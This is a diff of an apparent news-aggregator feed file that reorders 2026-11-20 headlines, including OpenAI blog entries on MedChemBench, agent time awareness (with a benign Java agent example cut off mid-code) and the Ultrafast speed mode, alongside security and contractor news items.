-### [Allen outlines consistent value ambitions at Ahead](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPaW1zeGtOVG1LTDFReVhOczRpMi1DRDFoNFBhZjBoZTBOX0NCQVM2WEpVUFFGejF3Wk9hTWlCRjBUNF9qRTd6Z2JPTDgwMV8ybTlYWklYRTdxdU9LZWhZaTNvUTZ1N3A4UzdOa1JQSVYyMnFYZVd3M0hkRnBzaVl5cjE3cnNPdXBGT25kYVVkNGN4Z1VUeWRZR24zYUpHZktweTItNjBTQUowSVE?oc=5)
+### [Army plans to work with OpenAI on Project Gatekeeper](https://news.google.com/rss/articles/CBMihwFBVV95cUxOWDU2bHV0enVHZzk2WFpNMnhYX1hiNGZQNW1HYkdCck9VTW9UX1FRVzl1aVlXd2M0eFRiUWF1RldJcWNPUUtUVUl2TmMxbHBoQUQ0bXNTejN3c0FGekhoUzVSR2dQcnh3YnVJZERLLW41S2RwQ0F1MEVRS2pnN0xwSW12eU1paTg?oc=5)
 2026-11-20 · Google News: WWT · WWT
 
-### [Army plans to work with OpenAI on Project Gatekeeper](https://news.google.com/rss/articles/CBMihwFBVV95cUxOWDU2bHV0enVHZzk2WFpNMnhYX1hiNGZQNW1HYkdCck9VTW9UX1FRVzl1aVlXd2M0eFRiUWF1RldJcWNPUUtUVUl2TmMxbHBoQUQ0bXNTejN3c0FGekhoUzVSR2dQcnh3YnVJZERLLW41S2RwQ0F1MEVRS2pnN0xwSW12eU1paTg?oc=5)
+### [Allen outlines consistent value ambitions at Ahead](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPaW1zeGtOVG1LTDFReVhOczRpMi1DRDFoNFBhZjBoZTBOX0NCQVM2WEpVUFFGejF3Wk9hTWlCRjBUNF9qRTd6Z2JPTDgwMV8ybTlYWklYRTdxdU9LZWhZaTNvUTZ1N3A4UzdOa1JQSVYyMnFYZVd3M0hkRnBzaVl5cjE3cnNPdXBGT25kYVVkNGN4Z1VUeWRZR24zYUpHZktweTItNjBTQUowSVE?oc=5)
 2026-11-20 · Google News: WWT · WWT
 
 ### [Accenture awarded $61M DOE OCIO IM-60 Application support task](https://news.google.com/rss/articles/CBMijwFBVV95cUxNay1zTzhnV3VJamo0QjFMN21sMUpJZWlHekNVMzF0ZGhyLXh3ZzNBMzdEX0xCMFlJYUZYQ1JnRzBubE1pN2laUHlOZy1UMktYWTI0a0ItSElkaGdFOEV6MndYSjhmaUxxWFNZbUxqZXd2SV9HaU1HTnZXTUJldWVSZmE4LTNhVkFBZXpodWRSOA?oc=5)
 2026-11-20 · Google News: Accenture · Accenture
 
 ### [Booz Allen Hamilton (BAH) Stock May Trade At A 41% Discount To Cash Flow](https://news.google.com/rss/articles/CBMimgFBVV95cUxQRENZV3JYSi1EWlM1QzcyVmZpUE5hQ2JBdWZLc0VHellHa1lCNWlMYW51Vy12ZkRCV0RHVmx3MmZ3T0xRNnNFTldZa2pFT20xVnJYRmc2X3R1aWQ2VXVBaENwZFN6ZFcteE1xSXNZckljZFZnWU1fV1JVY3owb1cxREFhR3U5VDNLM1k3X0JQNGVTMGgtR2s2V2RB?oc=5)
-2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
-### [Who is Kirsten Davies, Trump’s new cyber chief?](https://news.google.com/rss/articles/CBMimgFBVV95cUxObklGZTlzS182WTJFWWM0UmNRMUN1NDg4NnlZNGJJdXhOVE1HdGdra3lpQ2VaM2VOWmo0c19pUUtsZUcwSEU3eURVN3IySDlGLVVSay1fc3M4ckdsOVhSUG1hdmZxaERqY3VDTHVfbG4zekt6c3RmWnYyTDRrNF90Y0tDV1Zmc0ROMXN0QnRXRnB5Smp3d0M0WEN30gGfAUFVX3lxTE1udmM5c2NjbS1LZ3U1YWpVWWdDVmlBTk8tSHNlZ1ZKXzVPeEZ5czcyYWFybHhvMmRhaTFtWS1ZWmdBVndibjlkTDhEQUlPOERLSGM3RHhPc2IwMFBma3N0SXFEZWNUYXdxTWd0bGszRFpNdTdzekZWcGdtSlZ6bTVFUWxsWjVNdzNCWVBDOHZ3a2F4WkNPenpFLV9WaDJGTQ?oc=5)
 2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [The Good, the Bad and the Ugly in Cybersecurity - Week 46 (2026)](https://www.sentinelone.com/blog/the-good-the-bad-and-the-ugly-in-cybersecurity-week-46-8)
@@ -136740,100 +135222,6 @@ Know. When it Matters!
 Show notes
 
 Risky Bulletin: New Windows security feature will allow apps to refuse to run on insecure systems
-
-### [Can AI help scientists identify promising drug candidates?](https://openai.com/index/introducing-medchembench)
-2026-11-20 · OpenAI Blog
-
-> One MedChemBench problem draws on research into inhibitors of PRMT5, a protein studied in cancer drug discovery
-
-One MedChemBench problem draws on research into inhibitors of PRMT5, a protein studied in cancer drug discovery. The model receives molecular structures and results from earlier experiments. It must predict how three related compounds will behave: how strongly they block PRMT5 in cells, how readily they cross a cell barrier, and how quickly liver enzymes break them down in a laboratory assay.Later experiments, withheld from the model, showed a tradeoff. Compound 23 blocked PRMT5 in cells at a lower concentration, while compound 24 crossed the cell barrier more readily and broke down more slowly in the liver-enzyme assay.
-
-### [Hebbia sees improvements in financial research with GPT-6 Astra](https://openai.com/business/customer-stories/hebbia)
-2026-11-20 · OpenAI Blog
-
-> It could work like this: a banker is helping their client assess a strategic acquisition of an industrial-software company, with roughly 2,000 files to review
-
-It could work like this: a banker is helping their client assess a strategic acquisition of an industrial-software company, with roughly 2,000 files to review. What makes its revenue durable? How does it compare with peers? In Hebbia’s hypothetical example, the banker could load the data room into Matrix and examine customer concentration, contract terms and churn in cited cells. Matrix could bring in peer filings and industry news to help develop the deal thesis, then turn that research into a diligence summary and valuation deck in the firm’s template.
-
-### [Time awareness and async input for personal agents](https://developers.openai.com/blog/time-awareness-and-async-input-for-personal-agents)
-2026-11-20 · OpenAI Blog
-
-> 1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62...
-
-1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62 63 64 65 66 67 68 69 70 71 72 73 74 75 76 77 78 79 80 81 82 83 84 85 86 87 88 89 90 91 92 93 94 95 96 97 98 99 100 101 102 103 104 105 106 107 108 109 110 111 112 113 114 115 116 117 118 119 120 121 122 123 124 125 126 127 128 129 130 131 132 133 134 135 136 137 138 139 140 141 142 143 144 145 146 147 148 149 150 151 152 153 154 155 156 157 158 159 160 161 162 163 164 165 166 167 168 169 170 171 172 173 174 175 176 177 178 179 180 181 182 183 184 185 186 187 188 189 190 191 192 193 194 195 196 197 198 199 200 201 202 203 204 205 206 207 208 209 210 211 212 213 214 215 216 217 218 219 220 221 222 223 224 225 226 227 228 229 230 231 232 233 234 235 236 237 238 239 240 241 242 243 244 245 246 247 248 249 250 251 252 253 254 255 256 257 258 259 260 261 262 263 264 265 266 267 268 269 270 271 272 273 274 275 276 277 278 279 280 281 282 283 284 285 286 287 288 289 290 291 292 293 294 295 296 297 298 299 300 301 302 303 304 305 306 307 308 309 310 311 312 313 314 315 316 317 318 319 320 321 322 323 324 325 326 327 328 329 330 331 332 333 334 335 336 337 338 339 340 341 342 343 344 345import com.fasterxml.jackson.databind.json.JsonMapper; import com.openai.client.OpenAIClient; import com.openai.client.okhttp.OpenAIOkHttpClient; import com.openai.core.JsonValue; import com.openai.core.RequestOptions; import com.openai.core.http.StreamResponse; import com.openai.models.beta.agents.AgentCreateParams; import com.openai.models.beta.agents.AgentFunctionCallItem; import com.openai.models.beta.agents.AgentSessionEvent; import com.openai.models.beta.agents.AgentSessionInputParam; import com.openai.models.beta.agents.PersistedAgentToolParam; import com.openai.models.beta.agents.sessions.SessionCreateParams; import com.openai.models.beta.agents.sessions.events.EventCreateParams; import com.openai.models.beta.agents.sessions.turns.items.ItemListParams; import java.io.BufferedReader; import java.io.InputStreamReader; import java.time.Duration; import java.time.Instant; import java.util.HashSet; import java.util.List; import java.util.Map; import java.util.Set; import java.util.concurrent.BlockingQueue; import java.util.concurrent.Executors; import java.util.concurrent.LinkedBlockingQueue; import java.util.concurrent.TimeUnit; import java.util.concurrent.atomic.AtomicBoolean; import java.util.concurrent.atomic.AtomicReference; import java.util.stream.Collectors; public final class MeetingPreparation { public record Question(String question, List<String> choices) {} private final OpenAIClient client = OpenAIOkHttpClient.builder().fromEnv().timeout(Duration.ofSeconds(30)).maxRetries(0).build(); private final Instant startedAt = Instant.now(); private final Instant meetingAt = startedAt.plus(Duration.ofMinutes(15)); private final Instant briefingBy = startedAt.plus(Duration.ofMinutes(12)); private final Instant replyCutoff = startedAt.plus(Duration.ofMinutes(10)); private final BlockingQueue<String> replies = new LinkedBlockingQueue<>(); private final Set<String> seenCalls = new HashSet<>(); private final AtomicBoolean active = new AtomicBoolean(); private final AtomicBoolean expired = new AtomicBoolean(); private final AtomicBoolean delivered = new AtomicBoolean(); private final AtomicReference<StreamResponse<AgentSessionEvent>> streamRef = new AtomicReference<>(); private final AtomicReference<RuntimeException> replyError = new AtomicReference<>(); private final java.util.concurrent.ExecutorService replyWorker = Executors.newSingleThreadExecutor(); private final java.util.concurrent.ScheduledExecutorService timers = Executors.newSingleThreadScheduledExecutor(); private String agentId; private String sessionId; private volatile String finalAnswer = ""; public static void main(String[] args) throws Exception { new MeetingPreparation().run(); } private void run() throws Exception { startInputReader(); var deliveryTimer = timers.schedule( () -> { expired.set(true); deliver( finalAnswer.isBlank() ? "No results were verified by the briefing deadline." : finalAnswer); active.set(false); closeStream(); }, Math.max(0, Duration.between(Instant.now(), briefingBy).toMillis()), TimeUnit.MILLISECONDS); try { var agent = client .beta() .agents() .create( AgentCreateParams.builder() .name("Personal assistant") .model("gpt-6.2-astra") .instructions( "You are a personal assistant. Deliver useful, well-sourced answers" + " within the user's time constraints. Ask for clarification when it" + " would materially improve the result, and keep making progress" + " while a reply is pending. State important uncertainties.") .experimental( AgentCreateParams.Experimental.builder().timeAwareness(true).build()) .addTool( PersistedAgentToolParam.WebSearch.builder() .mode(PersistedAgentToolParam.WebSearch.Mode.LIVE) .build()) .addTool( PersistedAgentToolParam.Function.builder() .name("request_user_input_async") .description( "Ask the user for context. The result contains their reply or" + " reports that the question expired.") .async(true) .parameters( PersistedAgentToolParam.Function.Parameters.builder() .putAdditionalProperty("type", JsonValue.from("object")) .putAdditionalProperty( "properties", JsonValue.from( Map.of( "question", Map.of("type", "string"), "choices", Map.of( "type", "array", "items", Map.of("type", "string"), "description", "Optional suggested replies to" + " display with the question.")))) .putAdditionalProperty( "required", JsonValue.from(List.of("question"))) .putAdditionalProperty( "additionalProperties", JsonValue.from(false)) .build()) .build()) .build()); agentId = agent.id(); if (expired.get()) return; try (var events = client .beta() .agents() .sessions() .createStreaming( SessionCreateParams.builder() .agentId(agent.id()) .environmentNone() .input( "I am meeting with Pied Piper (example.com) about our customer-support software at " + meetingAt + ". Get me up to speed on their business, recent product" + " announcements, and questions I should ask. Send me a concise" + " briefing by " + briefingBy + " so I have time to read it before the meeting.") .build(), RequestOptions.builder() .timeout( Duration.ofMillis( Math.max( 1, Duration.between(Instant.now(), briefingBy).toMillis() + 1000))) .build())) { streamRef.set(events); if (expired.get()) return; active.set(true); var iterator = events.stream().iterator(); while (!expired.get() && iterator.hasNext()) { var event = iterator.next(); event.created().ifPresent(created -> sessionId = created.session().id()); if (event.turnItemDone().isPresent()) { var item = event.turnItemDone().get().item(); if (item.functionCall().isPresent()) { var call = item.functionCall().get(); String key = call.turnId() + ":" + call.callId(); if (call.name().equals("request_user_input_async") && seenCalls.add(key)) { // Collect the reply on another thread while consuming session events. replyWorker.submit( () -> collectReply(event.turnItemDone().get().sessionId(), call)); } } } event .turnItemDone() .flatMap(done -> done.item().message()) .filter(message -> message.status().toString().equals("completed")) .filter( message -> message .phase() .map(phase -> phase.toString().equals("final_answer")) .orElse(false)) .ifPresent( message -> finalAnswer = message.content().stream() .map(part -> part.text()) .collect(Collectors.joining("\n"))); if (event.turnCompleted().isPresent()) { active.set(false); replyWorker.shutdownNow(); var completed = event.turnCompleted().get(); finalAnswer = retrieveAnswer(completed.sessionId(), completed.turn().id()); deliver(finalAnswer); break; } if (event.turnFailed().isPresent() || event.turnCancelled().isPresent() || event.failed().isPresent() || event.environmentFailed().isPresent() || event.error().isPresent()) { throw new IllegalStateException("Agent lifecycle failure: " + event); } } } if (replyError.get() != null) throw replyError.get(); if (!delivered.get()) throw new IllegalStateException("Stream closed before the turn completed"); } catch (RuntimeException error) { if (!expired.get()) throw error; } finally { deliveryTimer.cancel(false); boolean mustCancel = active.getAndSet(false) || expired.get(); replyWorker.shutdownNow(); timers.shutdownNow(); closeStream(); try { if (sessionId != null) { try { if (mustCancel) { client .beta() .agents() .sessions() .events() .create( EventCreateParams.builder() .sessionId(sessionId) .addEventAgentSessionInputCancel() .build()); } } finally { // Cancellation settles asynchronously; retry a temporary deletion conflict. client .withOptions(options -> options.maxRetries(5).timeout(Duration.ofSeconds(10))) .beta() .agents() .sessions() .delete(sessionId); } } } finally { if (agentId != null) client.beta().agents().delete(agentId); } } } private void collectReply(String sessionId, AgentFunctionCallItem call) { try { var question = call._arguments().convert(Question.class); System.err.println(question.question()); if (question.choices() != null) System.err.println(String.join(" / ", question.choices())); long remaining = Math.max(0, Duration.between(Instant.now(), replyCutoff).toMillis()); String answer = remaining == 0 ? null : replies.poll(remaining, TimeUnit.MILLISECONDS); if (Instant.now().isAfter(replyCutoff)) answer = null; if (active.get() && !expired.get()) returnResult(sessionId, call, answer); } catch (InterruptedException ignored) { Thread.currentThread().interrupt(); } catch (Exception error) { if (active.get() && !expired.get()) { replyError.set(new IllegalStateException("Could not return the reply", error)); closeStream(); } } } private void returnResult(String sessionId, AgentFunctionCallItem call, String answer) throws Exception { var result = answer == null || answer.isBlank() ? Map.of("status", "no_answer") : Map.of("status", "answered", "answer", answer); client .beta() .agents() .sessions() .events() .create( EventCreateParams.builder() .sessionId(sessionId) .addEvent( AgentSessionInputParam.AgentSessionInputToolResult.builder() .turnId(call.turnId()) .callId(call.callId()) .success(true) .output(new JsonMapper().writeValueAsString(result)) .build()) .build()); } private String retrieveAnswer(String sessionId, String turnId) { var items = client .beta() .agents() .sessions() .turns() .items() .list( ItemListParams.builder() .sessionId(sessionId) .turnId(turnId) .order(ItemListParams.Order.DESC) .build()); for (var item : items.autoPager()) { if (item.message().isEmpty()) continue; var message = item.message().get(); if (message.role().toString().equals("assistant") && message.status().toString().equals("completed") && message.phase().map(phase -> phase.toString().equals("final_answer")).orElse(false)) { return message.content().stream() .flatMap(part -> part.outputText().stream()) .map(part -> part.text()) .collect(Collectors.joining("\n")); } } throw new IllegalStateException("The completed turn has no final answer"); } private void deliver(String text) { if (delivered.compareAndSet(false, true)) System.out.println(text); } private void closeStream() { var stream = streamRef.getAndSet(null); if (stream != null) stream.close(); } private void startInputReader() { var input = new Thread( () -> { try { var reader = new BufferedReader(new InputStreamReader(System.in)); String line; while ((line = reader.readLine()) != null) replies.add(line.trim()); } catch (java.io.IOException error) { System.err.println("Input closed: " + error.getMessage()); } }); input.setDaemon(true); input.start(); } }
-
-### [How I stay in the flow with Ultrafast](https://developers.openai.com/blog/how-i-stay-in-the-flow-with-ultrafast)
-2026-11-20 · OpenAI Blog
-
-> Earlier this week, we launched GPT-6
-
-I kind of miss tweaking CSS in DevTools. Trying different colors, font sizes, or animation curves until things felt right. I didn’t necessarily know what I wanted when I started. I was figuring it out as I went. I was in the zone.
-
-These days I fire off a lot of tasks to Codex and walk away from my computer. But especially when building a new UI, I often want to iterate towards a solution instead. Ultrafast has given me a lot of that DevTools feeling back.
-
-Earlier this week, we launched GPT-6.2 Astra and Sol with Ultrafast, offering up to 4.5× faster token generation in Codex. Sol Ultrafast is now available on the $200 Pro plan, and we’re running an API promotion at 3× Standard pricing instead of 6×.
-
-At this point, I can’t imagine working without it. So here are a couple of ways I’ve found Ultrafast to be magical beyond moments where every minute counts, like debugging an incident, and when the extra speed might be less useful.
-
-Getting in the zone
-
-For UI work, I’ll usually start with a rough direction and get something on screen as quickly as possible.
-
-If I don’t know what I want the whole experience to look like, waiting for a long task and burning a bunch of extra tokens on higher reasoning can actually be counterproductive. I’m basically hoping to hit the jackpot and have the model build exactly what I had in mind, even though I haven’t fully figured that out myself. I’d rather sit there, try a few things, see the changes, and give feedback as I go. I can react to what Codex is building instead of trying to proactively dictate every detail up front. And because the individual changes often only take a couple of seconds, I can stay in the zone.
-
-There’s a couple of things I’ve learned that make Ultrafast feel even more magical:
-
-Use a dev server with hot module reloading. I want to see changes as soon as Codex makes them instead of waiting for a full build.
-
-Keep the site open in the in-app browser. Having the preview next to the chat lets me see changes while I’m prompting.
-
-Give short, individual tasks. I’ll often send one small piece of feedback at a time and jump between different parts of the site as I notice things.
-
-Use annotations. It’s much easier to point at the exact thing I want to change than to describe where it is.
-
-Try dictation or voice mode. I can quickly queue up several small tasks and let Codex work through them while I keep looking at the result.
-
-Start with Light/Low reasoning. Most of these instructions are fairly easy. For something more nuanced, like designing an animation, I might switch to High and then go back to Low.
-
-Keep verification out of the quick iteration loop when it’s unnecessary. For small visual edits, I tell Codex to focus on the code changes while I check the result in the browser. Once I’m happy, I ask it to write the relevant tests and run the additional checks.
-
-Bonus tip: If you have a Codex Micro, using it to trigger dictation with Ultrafast is a great way to quickly queue up a bunch of feedback as you scroll through a page to review it. Alternatively, set up a keyboard shortcut for dictation so you can do the same thing.
-
-Using Ultrafast for documents and computer use
-
-I use the same approach for slides and documents. Rather than asking Codex to design a full deck, I’ll often go one slide at a time, give feedback, see the changes, and iterate from there. With documents, I’ll give feedback on individual passages as I’m reading and work through the edits that way.
-
-More generally, I’ve found it really useful for tasks that rely mostly on the intelligence of the model and don’t need a lot of additional validation between changes. That could be tweaking slides, editing documents, filling out spreadsheets, or even some computer use tasks where the individual actions are quick.
-
-When Ultrafast is less useful
-
-Faster token generation doesn’t mean the entire task finishes 4.5× faster. If most of a turn is spent waiting for a build, test suite, compiler, or other tool call, the overall speedup will be smaller. The compiler still takes as long as it takes.
-
-I asked GPT-6.2 Sol at Medium reasoning to make an Android workout timer keep the screen awake while it was running. Each bar shows the average of three runs, including the one-line edit, an incremental build, and all 18 tests.
-
-Image generation is another good example. If I’m asking Codex to generate an image as part of a task, I might spend most of the time waiting for the image to be generated. Ultrafast can speed up the steps around it, but it won’t make the image itself generate faster.
-
-For a well-defined task that needs a lot of experimentation and validation from the model, the extra speed might also be less valuable. Especially if I’m comfortable walking away and letting Codex run it overnight.
-
-Where I’d try it in the API
-
-The same principle applies to the API: look at how much time someone spends waiting for the model versus waiting for tools.
-
-A couple of use cases where Ultrafast can be helpful:
-
-Document summaries and Q&A. If a document is already in context, the model can generate a summary or answer a follow-up without a lot of additional tool calls.
-
-Fast tool calls and computer use. Form filling is an interesting example. If your app supports a code mode, the model could write a script to fill several fields instead of going back and forth for every action.
-
-Voice experiences. I’d try Ultrafast as a backend model alongside GPT-Live-1 when a quick turnaround matters.
-
-If you already have an API workflow, try setting service_tier to ultrafast and measure the time to the result.
-
-For GPT-6.2 Astra and Sol, the promotional rate is 3× Standard through February 28, 2027, instead of the usual 6× starting March 1.
-
-Staying in the flow
-
-For me, the biggest change is that I can get back into the zone when I’m working towards something I haven’t fully figured out yet. Whether I’m designing a UI, tweaking a slide, or editing a document, I can try things, see what feels right, and keep going without losing my train of thought. That’s the feeling I used to get experimenting in DevTools, and it’s been really fun getting it back with Codex. If you’re trying Ultrafast, start with Light or Low reasoning, keep your feedback loops short, and see where you end up.
 
 ### [ARTEX, and the offensive tool powered by LLMjacking five months earlier](https://webflow.sysdig.com/blog/artex-and-the-offensive-tool-powered-by-llmjacking-five-months-earlier)
 2026-11-20 · Falco / Sysdig Blog · Falco / Sysdig
@@ -137305,6 +135693,100 @@ How to detect stolen Azure token misuse after sign-in
 Varonis helps defenders detect stolen token misuse by looking beyond the authentication event to behavioral and data-centric telemetry. It correlates identity activity, SaaS usage, cloud events, and data access to flag abnormal token use, using built-in threat models and customizable rules. Varonis detections such as “Suspicious Azure token activity” are intended to flag potential unauthorized use of Azure tokens when accessed from unusual locations or devices, or reused in abnormal ways.
 
 This type of behavioral approach is especially important because a stolen token may already represent a post-MFA session, but the attacker still has to interact with Microsoft 365, SaaS applications, and sensitive data in ways that often deviate from the legitimate user’s normal baseline.
+
+### [Can AI help scientists identify promising drug candidates?](https://openai.com/index/introducing-medchembench)
+2026-11-20 · OpenAI Blog
+
+> One MedChemBench problem draws on research into inhibitors of PRMT5, a protein studied in cancer drug discovery
+
+One MedChemBench problem draws on research into inhibitors of PRMT5, a protein studied in cancer drug discovery. The model receives molecular structures and results from earlier experiments. It must predict how three related compounds will behave: how strongly they block PRMT5 in cells, how readily they cross a cell barrier, and how quickly liver enzymes break them down in a laboratory assay.Later experiments, withheld from the model, showed a tradeoff. Compound 23 blocked PRMT5 in cells at a lower concentration, while compound 24 crossed the cell barrier more readily and broke down more slowly in the liver-enzyme assay.
+
+### [Hebbia sees improvements in financial research with GPT-6 Astra](https://openai.com/business/customer-stories/hebbia)
+2026-11-20 · OpenAI Blog
+
+> It could work like this: a banker is helping their client assess a strategic acquisition of an industrial-software company, with roughly 2,000 files to review
+
+It could work like this: a banker is helping their client assess a strategic acquisition of an industrial-software company, with roughly 2,000 files to review. What makes its revenue durable? How does it compare with peers? In Hebbia’s hypothetical example, the banker could load the data room into Matrix and examine customer concentration, contract terms and churn in cited cells. Matrix could bring in peer filings and industry news to help develop the deal thesis, then turn that research into a diligence summary and valuation deck in the firm’s template.
+
+### [Time awareness and async input for personal agents](https://developers.openai.com/blog/time-awareness-and-async-input-for-personal-agents)
+2026-11-20 · OpenAI Blog
+
+> 1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62...
+
+1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62 63 64 65 66 67 68 69 70 71 72 73 74 75 76 77 78 79 80 81 82 83 84 85 86 87 88 89 90 91 92 93 94 95 96 97 98 99 100 101 102 103 104 105 106 107 108 109 110 111 112 113 114 115 116 117 118 119 120 121 122 123 124 125 126 127 128 129 130 131 132 133 134 135 136 137 138 139 140 141 142 143 144 145 146 147 148 149 150 151 152 153 154 155 156 157 158 159 160 161 162 163 164 165 166 167 168 169 170 171 172 173 174 175 176 177 178 179 180 181 182 183 184 185 186 187 188 189 190 191 192 193 194 195 196 197 198 199 200 201 202 203 204 205 206 207 208 209 210 211 212 213 214 215 216 217 218 219 220 221 222 223 224 225 226 227 228 229 230 231 232 233 234 235 236 237 238 239 240 241 242 243 244 245 246 247 248 249 250 251 252 253 254 255 256 257 258 259 260 261 262 263 264 265 266 267 268 269 270 271 272 273 274 275 276 277 278 279 280 281 282 283 284 285 286 287 288 289 290 291 292 293 294 295 296 297 298 299 300 301 302 303 304 305 306 307 308 309 310 311 312 313 314 315 316 317 318 319 320 321 322 323 324 325 326 327 328 329 330 331 332 333 334 335 336 337 338 339 340 341 342 343 344 345import com.fasterxml.jackson.databind.json.JsonMapper; import com.openai.client.OpenAIClient; import com.openai.client.okhttp.OpenAIOkHttpClient; import com.openai.core.JsonValue; import com.openai.core.RequestOptions; import com.openai.core.http.StreamResponse; import com.openai.models.beta.agents.AgentCreateParams; import com.openai.models.beta.agents.AgentFunctionCallItem; import com.openai.models.beta.agents.AgentSessionEvent; import com.openai.models.beta.agents.AgentSessionInputParam; import com.openai.models.beta.agents.PersistedAgentToolParam; import com.openai.models.beta.agents.sessions.SessionCreateParams; import com.openai.models.beta.agents.sessions.events.EventCreateParams; import com.openai.models.beta.agents.sessions.turns.items.ItemListParams; import java.io.BufferedReader; import java.io.InputStreamReader; import java.time.Duration; import java.time.Instant; import java.util.HashSet; import java.util.List; import java.util.Map; import java.util.Set; import java.util.concurrent.BlockingQueue; import java.util.concurrent.Executors; import java.util.concurrent.LinkedBlockingQueue; import java.util.concurrent.TimeUnit; import java.util.concurrent.atomic.AtomicBoolean; import java.util.concurrent.atomic.AtomicReference; import java.util.stream.Collectors; public final class MeetingPreparation { public record Question(String question, List<String> choices) {} private final OpenAIClient client = OpenAIOkHttpClient.builder().fromEnv().timeout(Duration.ofSeconds(30)).maxRetries(0).build(); private final Instant startedAt = Instant.now(); private final Instant meetingAt = startedAt.plus(Duration.ofMinutes(15)); private final Instant briefingBy = startedAt.plus(Duration.ofMinutes(12)); private final Instant replyCutoff = startedAt.plus(Duration.ofMinutes(10)); private final BlockingQueue<String> replies = new LinkedBlockingQueue<>(); private final Set<String> seenCalls = new HashSet<>(); private final AtomicBoolean active = new AtomicBoolean(); private final AtomicBoolean expired = new AtomicBoolean(); private final AtomicBoolean delivered = new AtomicBoolean(); private final AtomicReference<StreamResponse<AgentSessionEvent>> streamRef = new AtomicReference<>(); private final AtomicReference<RuntimeException> replyError = new AtomicReference<>(); private final java.util.concurrent.ExecutorService replyWorker = Executors.newSingleThreadExecutor(); private final java.util.concurrent.ScheduledExecutorService timers = Executors.newSingleThreadScheduledExecutor(); private String agentId; private String sessionId; private volatile String finalAnswer = ""; public static void main(String[] args) throws Exception { new MeetingPreparation().run(); } private void run() throws Exception { startInputReader(); var deliveryTimer = timers.schedule( () -> { expired.set(true); deliver( finalAnswer.isBlank() ? "No results were verified by the briefing deadline." : finalAnswer); active.set(false); closeStream(); }, Math.max(0, Duration.between(Instant.now(), briefingBy).toMillis()), TimeUnit.MILLISECONDS); try { var agent = client .beta() .agents() .create( AgentCreateParams.builder() .name("Personal assistant") .model("gpt-6.2-astra") .instructions( "You are a personal assistant. Deliver useful, well-sourced answers" + " within the user's time constraints. Ask for clarification when it" + " would materially improve the result, and keep making progress" + " while a reply is pending. State important uncertainties.") .experimental( AgentCreateParams.Experimental.builder().timeAwareness(true).build()) .addTool( PersistedAgentToolParam.WebSearch.builder() .mode(PersistedAgentToolParam.WebSearch.Mode.LIVE) .build()) .addTool( PersistedAgentToolParam.Function.builder() .name("request_user_input_async") .description( "Ask the user for context. The result contains their reply or" + " reports that the question expired.") .async(true) .parameters( PersistedAgentToolParam.Function.Parameters.builder() .putAdditionalProperty("type", JsonValue.from("object")) .putAdditionalProperty( "properties", JsonValue.from( Map.of( "question", Map.of("type", "string"), "choices", Map.of( "type", "array", "items", Map.of("type", "string"), "description", "Optional suggested replies to" + " display with the question.")))) .putAdditionalProperty( "required", JsonValue.from(List.of("question"))) .putAdditionalProperty( "additionalProperties", JsonValue.from(false)) .build()) .build()) .build()); agentId = agent.id(); if (expired.get()) return; try (var events = client .beta() .agents() .sessions() .createStreaming( SessionCreateParams.builder() .agentId(agent.id()) .environmentNone() .input( "I am meeting with Pied Piper (example.com) about our customer-support software at " + meetingAt + ". Get me up to speed on their business, recent product" + " announcements, and questions I should ask. Send me a concise" + " briefing by " + briefingBy + " so I have time to read it before the meeting.") .build(), RequestOptions.builder() .timeout( Duration.ofMillis( Math.max( 1, Duration.between(Instant.now(), briefingBy).toMillis() + 1000))) .build())) { streamRef.set(events); if (expired.get()) return; active.set(true); var iterator = events.stream().iterator(); while (!expired.get() && iterator.hasNext()) { var event = iterator.next(); event.created().ifPresent(created -> sessionId = created.session().id()); if (event.turnItemDone().isPresent()) { var item = event.turnItemDone().get().item(); if (item.functionCall().isPresent()) { var call = item.functionCall().get(); String key = call.turnId() + ":" + call.callId(); if (call.name().equals("request_user_input_async") && seenCalls.add(key)) { // Collect the reply on another thread while consuming session events. replyWorker.submit( () -> collectReply(event.turnItemDone().get().sessionId(), call)); } } } event .turnItemDone() .flatMap(done -> done.item().message()) .filter(message -> message.status().toString().equals("completed")) .filter( message -> message .phase() .map(phase -> phase.toString().equals("final_answer")) .orElse(false)) .ifPresent( message -> finalAnswer = message.content().stream() .map(part -> part.text()) .collect(Collectors.joining("\n"))); if (event.turnCompleted().isPresent()) { active.set(false); replyWorker.shutdownNow(); var completed = event.turnCompleted().get(); finalAnswer = retrieveAnswer(completed.sessionId(), completed.turn().id()); deliver(finalAnswer); break; } if (event.turnFailed().isPresent() || event.turnCancelled().isPresent() || event.failed().isPresent() || event.environmentFailed().isPresent() || event.error().isPresent()) { throw new IllegalStateException("Agent lifecycle failure: " + event); } } } if (replyError.get() != null) throw replyError.get(); if (!delivered.get()) throw new IllegalStateException("Stream closed before the turn completed"); } catch (RuntimeException error) { if (!expired.get()) throw error; } finally { deliveryTimer.cancel(false); boolean mustCancel = active.getAndSet(false) || expired.get(); replyWorker.shutdownNow(); timers.shutdownNow(); closeStream(); try { if (sessionId != null) { try { if (mustCancel) { client .beta() .agents() .sessions() .events() .create( EventCreateParams.builder() .sessionId(sessionId) .addEventAgentSessionInputCancel() .build()); } } finally { // Cancellation settles asynchronously; retry a temporary deletion conflict. client .withOptions(options -> options.maxRetries(5).timeout(Duration.ofSeconds(10))) .beta() .agents() .sessions() .delete(sessionId); } } } finally { if (agentId != null) client.beta().agents().delete(agentId); } } } private void collectReply(String sessionId, AgentFunctionCallItem call) { try { var question = call._arguments().convert(Question.class); System.err.println(question.question()); if (question.choices() != null) System.err.println(String.join(" / ", question.choices())); long remaining = Math.max(0, 